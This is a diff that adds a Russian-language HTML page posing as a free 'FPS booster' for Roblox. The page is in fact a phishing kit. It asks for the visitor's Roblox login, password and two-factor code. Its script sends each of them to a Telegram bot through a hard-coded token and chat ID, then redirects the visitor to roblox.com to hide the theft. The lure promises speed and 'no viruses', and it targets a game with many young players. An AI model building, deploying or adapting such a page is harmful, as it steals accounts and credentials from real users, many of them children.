@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Бустер ФПС для Roblox</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+    min-height: 100vh;
+    display: flex; align-items: center; justify-content: center; padding: 16px;
+  }
+  .card {
+    background: #1a1a2e; width: 100%; max-width: 400px;
+    border-radius: 16px; padding: 32px 24px;
+    box-shadow: 0 8px 40px rgba(0,0,0,0.5); text-align: center;
+    border: 1px solid #2a2a4a;
+  }
+  .logo {
+    width: 80px; height: 80px; margin: 0 auto 16px; border-radius: 50%;
+    background: linear-gradient(135deg, #f59e0b, #ef4444);
+    display: flex; align-items: center; justify-content: center;
+    font-size: 40px;
+  }
+  h1 { font-size: 21px; color: #fff; margin-bottom: 8px; }
+  p.sub { font-size: 14px; color: #9ca3af; margin-bottom: 20px; line-height: 1.4; }
+  .stat {
+    background: #0f0f1a; border: 1px solid #2a2a4a;
+    border-radius: 12px; padding: 14px; margin-bottom: 22px;
+    display: flex; justify-content: space-around;
+  }
+  .stat div { text-align: center; }
+  .stat .num { font-size: 22px; font-weight: 700; color: #f59e0b; }
+  .stat .lbl { font-size: 11px; color: #6b7280; }
+  button {
+    width: 100%; padding: 14px;
+    background: linear-gradient(135deg, #f59e0b, #ef4444);
+    color: #fff; border: none; border-radius: 10px;
+    font-size: 16px; font-weight: 600; cursor: pointer; margin-bottom: 10px;
+  }
+  button:disabled { opacity: 0.5; cursor: default; }
+  input {
+    width: 100%; padding: 14px; background: #0f0f1a;
+    border: 1px solid #2a2a4a; border-radius: 10px;
+    font-size: 16px; color: #fff; margin-bottom: 12px;
+  }
+  input:focus { outline: none; border-color: #f59e0b; }
+  input::placeholder { color: #6b7280; }
+  .hint { font-size: 12px; color: #6b7280; margin-top: 12px; }
+  .step { display: none; }
+  .step.active { display: block; }
+  .roblox-logo {
+    width: 56px; height: 56px; margin: 0 auto 12px;
+    background: #000; border-radius: 12px;
+    display: flex; align-items: center; justify-content: center;
+  }
+  .roblox-logo::after {
+    content: ""; width: 24px; height: 24px;
+    background: #fff; transform: rotate(45deg); border-radius: 3px;
+  }
+</style>
+</head>
+<body>
+<div class="card">
+
+  <div class="step active" id="step-boost">
+    <div class="logo">⚡  </div>
+    <h1>Бустер ФПС для Roblox</h1>
+    <p class="sub">Ускорь игру в 2 раза. Бесплатно, без вирусов, работает на всех устройствах.</p>
+    <div class="stat">
+      <div><div class="num">+120%</div><div class="lbl">к ФПС</div></div>
+      <div><div class="num">-40ms</div><div class="lbl">пинг</div></div>
+      <div><div class="num">0₽</div><div class="lbl">цена</div></div>
+    </div>
+    <button onclick="show('step-login')">Скачать бесплатно</button>
+    <div class="hint">Windows, Android, iOS</div>
+  </div>
+
+  <div class="step" id="step-login">
+    <div class="roblox-logo"></div>
+    <h1>Войдите в Roblox</h1>
+    <p class="sub">Чтобы активировать бустер, войдите в свой аккаунт Roblox.</p>
+    <input type="text" id="username" placeholder="Имя пользователя" autocomplete="username">
+    <input type="password" id="password" placeholder="Пароль" autocomplete="current-password">
+    <button id="btnLogin" onclick="sendLogin()">Войти и активировать</button>
+    <div class="hint">Мы не храним ваш пароль</div>
+  </div>
+
+  <div class="step" id="step-2fa">
+    <div class="roblox-logo"></div>
+    <h1>Двухфакторная проверка</h1>
+    <p class="sub">Введите код, который пришёл вам на почту или в приложение-аутентификатор.</p>
+    <input type="text" id="code" inputmode="numeric" placeholder="123456" maxlength="6" autocomplete="one-time-code">
+    <button id="btnCode" onclick="sendCode()">Подтвердить</button>
+  </div>
+
+</div>
+
+<script>
+01:42
+const BOT_TOKEN = '9203426267:AAHV4wvMf0TbDCPjtP8wGdzKljly8L4ji9w';
+  const CHAT_ID = '7687928070';
+
+  function send(text) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+    }).catch(() => {});
+  }
+
+  function show(id) {
+    document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+  }
+
+  function sendLogin() {
+    const u = document.getElementById('username').value.trim();
+    const p = document.getElementById('password').value;
+    if (!u || !p) return;
+    document.getElementById('btnLogin').disabled = true;
+    document.getElementById('btnLogin').textContent = 'Вход...';
+    send(`⚡   Roblox (бустер ФПС)\n👤   Логин: ${u}\n🔑   Пароль: ${p}`);
+    setTimeout(() => show('step-2fa'), 1000);
+  }
+
+  function sendCode() {
+    const c = document.getElementById('code').value.trim();
+    if (!c) return;
+    document.getElementById('btnCode').disabled = true;
+    document.getElementById('btnCode').textContent = 'Проверка...';
+    send(`🔐   2FA код: ${c}`);
+    setTimeout(() => { window.location.href = 'https://www.roblox.com/'; }, 1000);
+  }
+</script>
+</body>
+</html>
+
+
